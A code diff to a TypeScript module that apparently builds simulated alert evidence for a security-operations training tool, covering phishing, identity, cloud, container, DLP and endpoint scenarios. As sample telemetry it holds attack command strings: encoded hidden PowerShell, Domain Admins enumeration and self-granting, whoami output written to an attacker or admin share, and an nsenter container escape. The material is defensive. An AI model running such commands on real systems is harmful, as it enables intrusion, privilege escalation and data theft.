@@ -731,7 +731,7 @@ const EMAIL_V79_PROFILES: Record<string, EmailV79Profile> = {
     delivery: 'delivered — QR images bypass URL rewriting (no link to strip)',
     attach: [{ name: 'mfa-verify.png', type: 'QR code image (PNG)', size: '21.4 KB', verdict: 'QR decodes to hxxps://{d}/mfa — Microsoft look-alike credential form' }],
     urls: [{ url: 'hxxps://{d}/mfa', verdict: 'credential harvesting (decoded from QR) — phones bypass the proxy' }],
-    mitre: { id: 'T1598.002', name: 'Phishing: Spearphishing Link', tactic: 'Initial Access', explanation: 'The lure lives in an image so link filters see nothing; the decoded URL is the indicator.' },
+    mitre: { id: 'T1566.002', name: 'Phishing: Spearphishing Link', tactic: 'Initial Access', explanation: 'The lure lives in an image so link filters see nothing; the decoded URL is the indicator.' },
     note: 'QR content only visible after image decode — gateway URL scanning saw zero links on this message.',
   },
   'html-smuggling': {
@@ -953,7 +953,7 @@ const EMAIL_V79_PROFILES: Record<string, EmailV79Profile> = {
     auth: { spf: 'fail', dkim: 'none', dmarc: 'fail' },
     attach: [{ name: 'mfa-reset.png', type: 'QR code image (PNG)', size: '18.9 KB', verdict: 'QR decodes to hxxps://{d}/mfa — fake MFA reset portal harvesting tokens' }],
     urls: [{ url: 'hxxps://{d}/mfa', verdict: 'decoded from QR — credential + MFA-token capture (phones bypass the corp proxy)' }],
-    mitre: { id: 'T1598.002', name: 'Phishing: Spearphishing Link', tactic: 'Initial Access', explanation: 'Quishing: the lure lives inside an image, invisible to link scanners.' },
+    mitre: { id: 'T1566.002', name: 'Phishing: Spearphishing Link', tactic: 'Initial Access', explanation: 'Quishing: the lure lives inside an image, invisible to link scanners.' },
     note: 'The body contains no clickable link at all — the QR is the only path. IT-branding pretext plus bypass-by-image is the pattern.',
   },
   'p1-phish-shared-doc-lure': {
@@ -1042,7 +1042,7 @@ const EMAIL_V79_PROFILES: Record<string, EmailV79Profile> = {
     delivery: 'quarantined — whaling attempt referencing an unannounced deal',
     auth: { spf: 'fail', dkim: 'none', dmarc: 'fail' },
     urls: [{ url: 'hxxps://{d}/sign', verdict: 'fake document-signing page targeting the CFO' }],
-    mitre: { id: 'T1566.003', name: 'Phishing: Spearphinking via Service', tactic: 'Initial Access', explanation: 'Whaling: deal-specific pretext aimed at an executive with signing authority.' },
+    mitre: { id: 'T1566.003', name: 'Phishing: Spearphishing via Service', tactic: 'Initial Access', explanation: 'Whaling: deal-specific pretext aimed at an executive with signing authority.' },
     note: 'The subject references an unannounced M&A codename — either an insider leak or a guess. Escalate regardless of click outcome; the CFO is the target and the deal name is the credential.',
   },
   'p1-phish-sms-registry': {
@@ -1372,7 +1372,29 @@ export function buildEvidence(inp: EvidenceInput): AlertEvidence {
   }
 
   // ============ IDENTITY / IAM ============
-  if (key === 'impossible-travel' || key === 'mfa-fatigue' || key === 'password-spray' || key === 'oauth-abuse' || key === 'batch-logins') {
+  if (key === 'batch-logins') {
+    identity = {
+      accountType: 'service account (ETL / directory sync)',
+      privilegeLevel: 'read-only directory bind',
+      authHistory: [
+        { ts: isoMinus(createdAt, 1800), user: u, result: 'success', method: 'LDAPS bind (kerberos)', src: s, geo: 'Ashburn, US (internal DC)', note: 'scheduled nightly sync window' },
+        { ts: isoMinus(createdAt, 900), user: u, result: 'success', method: 'LDAPS bind (kerberos)', src: s, geo: 'Ashburn, US (internal DC)', note: 'burst bind volume during batch job' },
+      ],
+      sessions: [{ id: `SES-${hex(6).toUpperCase()}`, startedAt: isoMinus(createdAt, 1800), status: 'active', src: s, geo: 'internal', device: h, trust: 'domain-joined server' }],
+      mfa: { method: 'non-interactive service principal', registered: isoMinus(createdAt, 7776000), events: [{ ts: isoMinus(createdAt, 900), method: 'kerberos', result: 'bound cleanly', note: 'matches registered ETL schedule' }] },
+      riskSignals: ['authentication volume above 7-day rolling mean', 'zero failed password attempts', 'single registered internal source IP'],
+    }
+    events.push(
+      ev('LDAP-2889', 900, createdAt, 'High-volume LDAPS binds', `${u} issued elevated bind count from ${s} inside scheduled sync window — zero failures.`),
+      ev('EID-8601', 60, createdAt, 'Service-principal baseline check', `Check CMDB/change schedule to confirm whether ${u} owns this batch window.`),
+    )
+    attackTimeline.push(
+      tl(1800, createdAt, 'user', 'Scheduled bind wave started', `${u} from ${s}`),
+      tl(0, createdAt, 'system', 'Volume threshold fired', meta?.rule ?? 'IAM rule'),
+    )
+    relatedUsers = [u]
+    relatedAssets = ['dc-01', h]
+  } else if (key === 'impossible-travel' || key === 'mfa-fatigue' || key === 'password-spray' || key === 'oauth-abuse') {
     const geo = a.enrichment.srcGeo
     const homeGeo = 'Ashburn, US (HQ)'
     const isFatigue = key === 'mfa-fatigue'
@@ -1469,7 +1491,7 @@ export function buildEvidence(inp: EvidenceInput): AlertEvidence {
         { pid: '7312', name: 'net.exe', cmd: 'net group "Domain Admins" /domain', parent: 'powershell.exe (7288)', user: u, note: 'discovery — AD group enumeration' },
       ] : isLat ? [
         { pid: '3120', name: 'wmiexec/psexec pattern', cmd: key === 'lateral-wmi' ? 'wmiprvse.exe -Embedding (remote WMI exec from 10.0.2.55)' : 'PSEXESVC.exe installed as service by 10.0.2.55', user: 'SYSTEM', note: 'remote execution from compromised workstation' },
-        { pid: '3400', name: 'cmd.exe', cmd: 'cmd.exe /c whoami >> \\\\ attacker-share\\out.txt', parent: 'wmiprvse.exe (3120)', user: 'SYSTEM', note: 'command output exfil to admin share' },
+        { pid: '3400', name: 'cmd.exe', cmd: 'cmd.exe /c whoami >> \\\\filesrv-01\\admin$\\out.txt', parent: 'wmiprvse.exe (3120)', user: 'SYSTEM', note: 'command output exfil to admin share' },
       ] : [
         { pid: '4108', name: 'WINWORD.EXE', cmd: 'WINWORD.EXE /n "PasswordReset.docm"', user: u },
         { pid: '5212', name: 'powershell.exe', cmd: 'powershell -nop -w hidden -enc SQBFAFgA...', parent: 'WINWORD.EXE (4108)', user: u },
@@ -1547,7 +1569,6 @@ export function buildEvidence(inp: EvidenceInput): AlertEvidence {
       bytesIn: isBeacon ? 84_224 : isDdos ? 0 : rr(900_000, 42_000_000),
       bytesOut: isBeacon ? 1_203_200 : isDdos ? 0 : rr(120_000, 4_200_000),
     }
-    logs.push(log(isBf ? 'SIEM (auth)' : isDns ? 'DNS Security' : 'NDR/IDS', 1, createdAt, a.rawLog))
     if (isBf) {
       logs.push(log('SSH daemon (target)', 0, createdAt, `${isoMinus(createdAt, 0)} sshd[1321]: Failed password for root from ${s} port ${rr(40000, 60000)} ssh2 — 214 failures in 6m, then: Accepted password for root from ${s}`))
       events.push(
@@ -1587,7 +1608,7 @@ export function buildEvidence(inp: EvidenceInput): AlertEvidence {
       relatedAssets = [dst]
     }
     if (isDns) {
-      events.push(ev('DNS-5510', 300, createdAt, 'Tunnel detection', 'TXT query entropy 7.2 bits/char; 1,842 unique subdomains under ' + d + ' in 90 min — encoded data channel.'))
+      events.push(ev('DNS-5510', 300, createdAt, 'Tunnel detection', 'TXT query entropy 4.7 bits/char; 1,842 unique subdomains under ' + d + ' in 90 min — encoded data channel.'))
       mitre.push({ id: 'T1071.004', name: 'Application Layer Protocol: DNS', tactic: 'Command and Control', subTechnique: '.004', explanation: 'DNS TXT queries carry encoded C2 traffic / exfil — classic tunneling.' })
       relatedAssets = [h]
     }
@@ -1654,7 +1675,29 @@ export function buildEvidence(inp: EvidenceInput): AlertEvidence {
   }
 
   // ============ CLOUD ============
-  if (key === 'cloud-key' || key === 'container-escape' || key === 'cloud-suspicious-login' || key === 'public-storage') {
+  if (key === 'container-escape') {
+    cloud = {
+      provider: 'Kubernetes (audit.k8s.io/v1)',
+      account: `system:serviceaccount:prod:${u}`,
+      apiCalls: [
+        { ts: isoMinus(createdAt, 900), call: 'pods/create (privileged:true, hostPID:true)', resource: 'namespace/prod pod/diag-helper', verdict: 'review' },
+        { ts: isoMinus(createdAt, 420), call: 'pods/exec (nsenter -t 1 -m -u -i -n)', resource: `node/${h}`, verdict: 'review' },
+        { ts: isoMinus(createdAt, 180), call: 'secrets/list', resource: 'namespace/kube-system', verdict: 'review' },
+      ],
+      resources: [`node/${h}`, 'namespace/prod', 'namespace/kube-system'],
+    }
+    events.push(
+      ev('K8S-6443', 900, createdAt, 'Privileged pod admitted', `Pod created with privileged=true and hostPID=true on node ${h} by ${u}.`),
+      ev('K8S-6444', 420, createdAt, 'Namespace escape syscall', `nsenter targeting PID 1 observed inside container on ${h} — review kubelet audit and node runtime logs.`),
+    )
+    attackTimeline.push(
+      tl(900, createdAt, 'unattributed', 'Privileged pod scheduled', `hostPID=true on ${h}`),
+      tl(420, createdAt, 'unattributed', 'pods/exec nsenter invoked', 'host mount namespace targeted'),
+      tl(0, createdAt, 'system', 'Detection fired', meta?.rule ?? 'k8s rule'),
+    )
+    mitre.push({ id: 'T1611', name: 'Escape to Host', tactic: 'Privilege Escalation', explanation: 'Privileged container with hostPID can enter the node mount namespace via nsenter.' })
+    relatedAssets = [h, 'k8s-cluster-prod']
+  } else if (key === 'cloud-key' || key === 'cloud-suspicious-login' || key === 'public-storage') {
     const isKey = key === 'cloud-key'
     const isStore = key === 'public-storage'
     cloud = {
@@ -1678,7 +1721,6 @@ export function buildEvidence(inp: EvidenceInput): AlertEvidence {
           ],
       resources: isStore ? ['s3://prod-data-lake/crm-exports/ (1.2M rows, PII)', 's3://prod-data-lake/finance/'] : ['secretsmanager:prod/*', 's3://prod-data-lake', 'iam:user/corp-admin'],
     }
-    logs.push(log(isStore ? 'CSPM' : 'CloudTrail', 1, createdAt, a.rawLog))
     events.push(
       ev('CT-4410', 3500, createdAt, 'CloudTrail: anomaly', isKey ? 'Access key used from new ASN (AS' + rr(10000, 65000) + ') with no prior 90-day history — CI keys never call GetSecretValue.' : 'ConsoleLogin from new geo without MFA; CreateAccessKey within 2 min — takeover pattern.'),
       ev('CSPM-220', 60, createdAt, 'Posture drift detected', isStore ? 'Bucket ACL changed to public-read — CSPM auto-flagged within 60s.' : 'IAM drift: AdministratorAccess attached to monitoring role.'),
@@ -1696,7 +1738,26 @@ export function buildEvidence(inp: EvidenceInput): AlertEvidence {
   }
 
   // ============ DATA / DLP / INSIDER ============
-  if (key === 'data-exfil' || key === 'insider-usb' || key === 'mass-download' || key === 'insider-privilege' || key === 'backup-exfil-lookalike') {
+  if (key === 'backup-exfil-lookalike') {
+    const rawGbB = Number(/"bytes":"(\d+)GB"/.exec(a.rawLog)?.[1] ?? 0)
+    const volGbB = rawGbB > 0 ? rawGbB : (100 + rr(0, 600))
+    const rawJobB = /"job":"BACKUP-(\d+)"/.exec(a.rawLog)?.[1] ?? String(rr(100, 999))
+    network = {
+      connections: [{ ts: isoMinus(createdAt, 3600), proto: 'TCP', src: h, dst: '10.0.9.20', dstPort: 10000, info: `${volGbB} GB to internal vault — job BACKUP-${rawJobB}`, verdict: 'benign — internal vault' }],
+      dns: [{ ts: isoMinus(createdAt, 3660), query: 'vault.internal.example', qtype: 'A', answer: '10.0.9.20' }],
+      userAgent: 'backup-agent/4.12',
+    }
+    events.push(
+      ev('BKP-1040', 3600, createdAt, 'Scheduled transfer started', `Job BACKUP-${rawJobB} initiated ${volGbB} GB transfer from ${h} to 10.0.9.20:10000.`),
+      ev('DLP-8801', 60, createdAt, 'Volume heuristic triggered', `Verify job BACKUP-${rawJobB} against CMDB and the nightly backup change window.`),
+    )
+    attackTimeline.push(
+      tl(3600, createdAt, 'system', 'Backup transfer started', `${volGbB} GB -> 10.0.9.20:10000`),
+      tl(0, createdAt, 'system', 'Volume rule fired', meta?.rule ?? 'DLP rule'),
+    )
+    relatedUsers = [u]
+    relatedAssets = [h, '10.0.9.20 (internal vault)']
+  } else if (key === 'data-exfil' || key === 'insider-usb' || key === 'mass-download' || key === 'insider-privilege') {
     const isInsider = key === 'insider-usb' || key === 'insider-privilege'
     // v67(c): DLP volumes are PARSED from the alert's own rawLog, never
     // re-drawn — evidence must agree with the log the analyst reads.
@@ -1710,7 +1771,7 @@ export function buildEvidence(inp: EvidenceInput): AlertEvidence {
     const volGb = rawGb > 0 ? rawGb : (100 + rr(0, 899))
     const jobId = rawJob ?? String(rr(100, 999))
     network = {
-      connections: key === 'backup-exfil-lookalike'
+      connections: String(key) === 'backup-exfil-lookalike'
         ? [{ ts: isoMinus(createdAt, 7200), proto: 'TCP', src: h, dst: '10.0.9.20', dstPort: 10000, info: `${volGb} GB to internal backup vault — job BACKUP-${jobId} OK`, verdict: 'benign — sanctioned vault' }]
         : [{ ts: isoMinus(createdAt, 600), proto: 'HTTPS', src: h, dst: s, dstPort: 443, info: `${volMb} MB ${isInsider ? 'to personal cloud drive' : 'outbound — no business justification on file'}`, verdict: 'suspected exfil channel' }],
       dns: [{ ts: isoMinus(createdAt, 660), query: isInsider ? 'sync.personal-drive.example' : d, qtype: 'A', answer: s, verdict: isInsider ? 'unsanctioned SaaS' : 'uncategorized' }],
@@ -1720,7 +1781,7 @@ export function buildEvidence(inp: EvidenceInput): AlertEvidence {
       deviceId: `WS-${hex(6).toUpperCase()}`, os: 'Windows 11 23H2', agentVersion: 'EDR 7.4.2 + DLP 5.1', loggedInUser: u,
       processTree: key === 'insider-privilege'
         ? [
-          { pid: '5120', name: 'powershell.exe', cmd: 'Add-ADGroupMember -Identity "Domain Admins" -Members npatel', user: u, note: 'self-granted Domain Admin — outside change process' },
+          { pid: '5120', name: 'powershell.exe', cmd: `Add-ADGroupMember -Identity "Domain Admins" -Members ${u}`, user: u, note: 'self-granted Domain Admin — outside change process' },
           { pid: '5150', name: 'mmc.exe', cmd: 'dsa.msc (ADUC)', parent: 'powershell.exe (5120)', user: u, note: 'admin console from workstation (tiering violation)' },
         ]
         : [
@@ -1732,9 +1793,9 @@ export function buildEvidence(inp: EvidenceInput): AlertEvidence {
       persistence: undefined,
     }
     events.push(
-      ev('DLP-8810', 600, createdAt, 'DLP rule match', `${isInsider ? 'USB mass-copy' : 'Cloud upload'} of CONFIDENTIAL data by ${u}: ${rr(200, 900)} MB. Policy: DATA-EXFIL-VOL. Action: ${isInsider ? 'block + alert' : 'alert only (monitor mode)'}.`),
+      ev('DLP-8810', 600, createdAt, 'DLP rule match', `${isInsider ? 'USB mass-copy' : 'Cloud upload'} of CONFIDENTIAL data by ${u}: ${volMb} MB. Policy: DATA-EXFIL-VOL. Action: ${isInsider ? 'block + alert' : 'alert only (monitor mode)'}.`),
       ev('UEBA-2210', 540, createdAt, 'UEBA anomaly', isInsider ? 'User activity 8.2σ above personal baseline; HR notice-period flag active (via SOC manager channel).' : 'Volume 6.1σ above host baseline; destination has no business record.'),
-      ...(key === 'insider-privilege' ? [ev('DIR-4728', 520, createdAt, 'AD group membership change', 'npatel added to Domain Admins by npatel (self-service — no change ticket CHG-* found)')] : []),
+      ...(key === 'insider-privilege' ? [ev('DIR-4728', 520, createdAt, 'AD group membership change', `${u} added to Domain Admins by ${u} (self-service — no change ticket CHG-* found)`)] : []),
     )
     attackTimeline.push(
       tl(86400 * 7, createdAt, 'insider', 'Behavior drift begins', isInsider ? 'Late-night logins, access outside role (30-day UEBA window)' : 'Reconnaissance of file shares'),
@@ -1842,7 +1903,7 @@ export function buildEvidence(inp: EvidenceInput): AlertEvidence {
         { id: 'T1685', name: 'Disable or Modify Tools', tactic: 'Defense Impairment', explanation: 'Real-time protection disabled via Set-MpPreference before payload staging.' },
         { id: 'T1059.001', name: 'PowerShell', tactic: 'Execution', explanation: 'AV disable delivered through a PowerShell one-liner spawned by the document.' },
       ] : []),
-      ...(isSvc ? [{ id: 'T1035', name: 'Service Execution', tactic: 'Execution', explanation: 'Payload launched via a registered service running as LOCAL SYSTEM.' }] : []),
+      ...(isSvc ? [{ id: 'T1569.002', name: 'System Services: Service Execution', tactic: 'Execution', explanation: 'Payload launched via a registered service running as LOCAL SYSTEM.' }] : []),
       ...(isOutbreak ? [{ id: 'T1021.002', name: 'SMB/Windows Admin Shares', tactic: 'Lateral Movement', explanation: 'Staggered spread pattern indicates share-to-share copying between executions.' }] : []),
     )
     relatedUsers = [u]
@@ -2038,6 +2099,85 @@ export function buildEvidence(inp: EvidenceInput): AlertEvidence {
     )
     mitre.push({ id: 'T1685.005', name: 'Clear Windows Event Logs', tactic: 'Defense Impairment', explanation: isGap ? 'Stopping the forwarder achieves the same blindness as clearing logs, without the 1102 event — check for both.' : 'Manual clearance of the Security log is a hallmark anti-forensic action.' })
     relatedAssets = [h]
+  }
+
+  // Category-aware structured fallback so every alert carries correlated events, timeline, and domain tab data
+  if (events.length === 0) {
+    const ruleLabel = meta?.rule ?? a.type
+    if (category === 'Identity Security') {
+      identity ??= {
+        accountType: u.startsWith('svc') ? 'service account' : 'corporate user',
+        privilegeLevel: /admin|root|priv|dc/i.test(a.title + ' ' + u) ? 'elevated' : 'standard',
+        authHistory: [
+          { ts: evt(1800), user: u, result: 'success', method: 'SSO / MFA', src: s, geo: a.enrichment?.srcGeo ?? 'unknown', note: 'observed in triggering window' },
+          { ts: evt(86400), user: u, result: 'success', method: 'SSO / MFA', src: '10.0.1.15', geo: 'Ashburn, US (HQ)', note: '30-day baseline reference' },
+        ],
+        sessions: [{ id: `SES-${hex(6).toUpperCase()}`, startedAt: evt(1800), status: 'active', src: s, geo: a.enrichment?.srcGeo ?? 'unknown', device: h, trust: 'verify in Intune/MDM' }],
+        mfa: { method: 'check IdP method log', registered: evt(7776000), events: [{ ts: evt(1800), method: 'token/claim', result: 'inspect SignInLogs' }] },
+        riskSignals: [`Rule ${ruleLabel} triggered on ${u}`, `Compare source IP ${s} against 30d sign-in history`],
+      }
+      events.push(
+        ev('IDP-1102', 1800, createdAt, 'Baseline sign-in check', `Prior session for ${u} logged before rule ${ruleLabel} fired from ${s}.`),
+        ev('IDP-1108', 30, createdAt, 'Identity detection fired', `${a.source} flagged ${a.type} on ${u} / ${h}. Pivot to conditional access and token grants.`),
+      )
+    } else if (category === 'Cloud Security' || /k8s|kubernetes|container|gcp|azure|cloud|terraform/i.test(a.source + ' ' + a.type)) {
+      const isK8s = /k8s|kubernetes|container|pod|etcd/i.test(a.source + ' ' + a.title)
+      cloud ??= {
+        provider: isK8s ? 'Kubernetes (audit.k8s.io/v1)' : /gcp/i.test(a.source + ' ' + a.rawLog) ? 'GCP Cloud Audit Logs' : 'Cloud Control Plane',
+        account: `${u} @ ${h}`,
+        apiCalls: [
+          { ts: evt(600), call: a.type, resource: h, verdict: 'review' },
+          { ts: evt(180), call: 'audit.lookup', resource: `src:${s}`, verdict: 'review' },
+        ],
+        resources: [h, `principal:${u}`],
+      }
+      events.push(
+        ev(isK8s ? 'K8S-4001' : 'CLD-4001', 600, createdAt, 'Control-plane event observed', `Principal ${u} performed activity touching ${h} from ${s}.`),
+        ev(isK8s ? 'K8S-4009' : 'CLD-4009', 20, createdAt, 'Policy / drift rule triggered', `Rule ${ruleLabel} fired — check IAM binding, CI/CD runner IP, and change window.`),
+      )
+    } else if (category === 'Endpoint Security' || category === 'Persistence') {
+      endpoint ??= {
+        deviceId: `HOST-${hex(6).toUpperCase()}`,
+        os: /mac|dmg|launchagent/i.test(a.title + ' ' + a.rawLog) ? 'macOS 15' : /linux|ssh|sudo|cron/i.test(a.title + ' ' + a.rawLog) ? 'Ubuntu 24.04 LTS' : 'Windows 11 Enterprise',
+        agentVersion: 'EDR 7.5.1',
+        loggedInUser: u,
+        processTree: [
+          { pid: '2104', name: 'parent-proc', cmd: `context for ${h}`, user: u, note: 'inspect parent lineage in EDR' },
+          { pid: '4188', name: 'flagged-proc', cmd: a.rawLog.split('\n').pop()?.slice(0, 140) ?? a.type, parent: 'parent-proc (2104)', user: u },
+        ],
+        files: [],
+      }
+      events.push(
+        ev('EDR-4688', 300, createdAt, 'Endpoint telemetry captured', `Host ${h} (${u}) generated precursor process/persistence event matching ${ruleLabel}.`),
+        ev('EDR-4690', 15, createdAt, 'Behaviour rule fired', `Check signer, prevalence, and parent/child lineage before containment.`),
+      )
+    } else if (category === 'Network Security' || category === 'Web Security' || category === 'Application & API Security') {
+      network ??= {
+        connections: [
+          { ts: evt(240), proto: a.protocol ?? 'TCP', src: s, dst: dst ?? h, dstPort: a.dstPort ?? 443, info: `${a.source} flow context (${ruleLabel})` },
+          { ts: evt(30), proto: a.protocol ?? 'TCP', src: s, dst: dst ?? h, dstPort: a.dstPort ?? 443, info: `triggering session — inspect volume, headers, and baseline` },
+        ],
+        ...(d ? { dns: [{ ts: evt(260), query: d, qtype: 'A', answer: dst ?? s }] } : {}),
+      }
+      events.push(
+        ev('NET-3001', 240, createdAt, 'Precursor flow observed', `${a.source} logged traffic between ${s} and ${dst ?? h}:${a.dstPort ?? 443}.`),
+        ev('NET-3009', 15, createdAt, 'Detection rule fired', `${ruleLabel} triggered — validate authz, request rate, and peer baseline.`),
+      )
+    } else {
+      events.push(
+        ev('SIEM-1001', 300, createdAt, 'Supporting telemetry event', `${a.source} recorded context for ${h} / ${u} (${s}) prior to ${ruleLabel}.`),
+        ev('SIEM-1009', 15, createdAt, 'Rule triggered', `Verify scope, asset criticality, and adjacent sensor pivots before classifying.`),
+      )
+    }
+    if (attackTimeline.length === 0) {
+      attackTimeline.push(
+        tl(600, createdAt, 'system', 'Precursor window opened', `Baseline check for ${h} / ${u}`),
+        tl(120, createdAt, 'unattributed', 'Flagged activity observed', `${a.source} · ${a.type}`),
+        tl(0, createdAt, 'system', 'Detection fired', ruleLabel),
+      )
+    }
+    if (!relatedUsers.length && u && u !== 'n/a' && u !== 'N/A') relatedUsers = [u]
+    if (!relatedAssets.length && h) relatedAssets = [h]
   }
 
   // correlation evidence for chains
